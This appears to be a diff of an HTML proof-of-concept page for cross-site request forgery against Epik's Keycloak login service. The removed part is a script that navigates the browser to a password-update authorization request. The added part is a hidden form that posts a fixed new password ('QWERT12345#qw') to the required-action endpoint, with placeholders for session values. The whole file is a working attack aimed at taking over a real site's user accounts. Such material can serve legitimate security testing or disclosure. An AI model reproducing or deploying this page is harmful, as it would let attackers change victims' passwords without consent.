@@ -3,52 +3,64 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Epik CSRF Test</title>
+    <title>Epik Password Change CSRF Test</title>
+<style>
+    body {
+        background: #111827;
+        color: #f9fafb;
+        font-family: Arial, sans-serif;
+        padding: 30px;
+    }
+    .container {
+        max-width: 650px;
+        margin: auto;
+        background: #1f2937;
+        padding: 25px;
+        border-radius: 10px;
+    }
+    button {
+        background: #2563eb;
+        color: white;
+        padding: 12px 22px;
+        border: 0;
+        border-radius: 6px;
+        cursor: pointer;
+    }
+    input {
+        display: block;
+        width: 95%;
+        padding: 10px;
+        margin: 10px 0;
+    }
+</style>
 </head>
 <body>
-<h2>Epik UPDATE_PASSWORD Request Test</h2>
-<button id="run">Run PoC</button>
-<pre id="status">Ready</pre>
-<script>
-"use strict";
-const TARGET =
-"https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth";
-const PARAMETERS = [
-    ["client_id", "account-console"],
-    ["redirect_uri",
-     "https://id.epik.com/auth/realms/epik/account/account-security/signing-in"],
-    ["state", "6aab2612-14e6-42c1-bc5f-124befe8cb32"],
-    ["response_mode", "query"],
-    ["response_type", "code"],
-    ["scope", "openid"],
-    ["nonce", "82b40efe-cce0-469b-bf0a-ddeae88d26b1"],
-    ["kc_action", "UPDATE_PASSWORD"],
-    ["code_challenge",
-     "9ji9fT-qS1DjIELPV1JbLcRsEo_02gC_sepajf8o6Og"],
-    ["code_challenge_method", "S256"]
-];
-document.getElementById("run").addEventListener("click", function () {
-    const params = new URLSearchParams();
-    for (const [key, value] of PARAMETERS) {
-        params.append(key, value);
-    }
-    const requestURL = TARGET + "?" + params.toString();
-    // Validate all 10 parameters
-    const generated = new URL(requestURL);
-    const missing = PARAMETERS.filter(([key, value]) =>
-        generated.searchParams.get(key) !== value
-    );
-    if (missing.length > 0 || generated.searchParams.size !== 10) {
-        document.getElementById("status").textContent =
-            "Validation failed: " + JSON.stringify(missing);
-        return;
-    }
-    document.getElementById("status").textContent =
-        "All 10 parameters validated.\n\n" + requestURL;
-    console.log("Full GET Request:", requestURL);
-    // Navigate using a GET request
-    window.location.assign(requestURL);
-});
-</script>
+<div class="container">
+<h2>Epik Password Change Test</h2>
+<p>POST Request – Keycloak UPDATE_PASSWORD</p>
+<form
+    id="passwordForm"
+    method="POST"
+    enctype="application/x-www-form-urlencoded"
+    action="https://id.epik.com/auth/realms/epik/login-actions/required-action">
+    <input type="hidden" name="session_code"
+           value="INSERT_FRESH_TEST_SESSION_CODE">
+    <input type="hidden" name="execution"
+           value="UPDATE_PASSWORD">
+    <input type="hidden" name="client_id"
+           value="account-console">
+    <input type="hidden" name="tab_id"
+           value="INSERT_FRESH_TEST_TAB_ID">
+    <input type="hidden" name="client_data"
+           value="INSERT_FRESH_TEST_CLIENT_DATA">
+    <input type="hidden" name="password-new"
+           value="QWERT12345#qw">
+    <input type="hidden" name="password-confirm"
+           value="QWERT12345#qw">
+    <button type="submit">
+        Submit Password Change Test
+    </button>
+</form>
+</div>
 </body>
 </html>
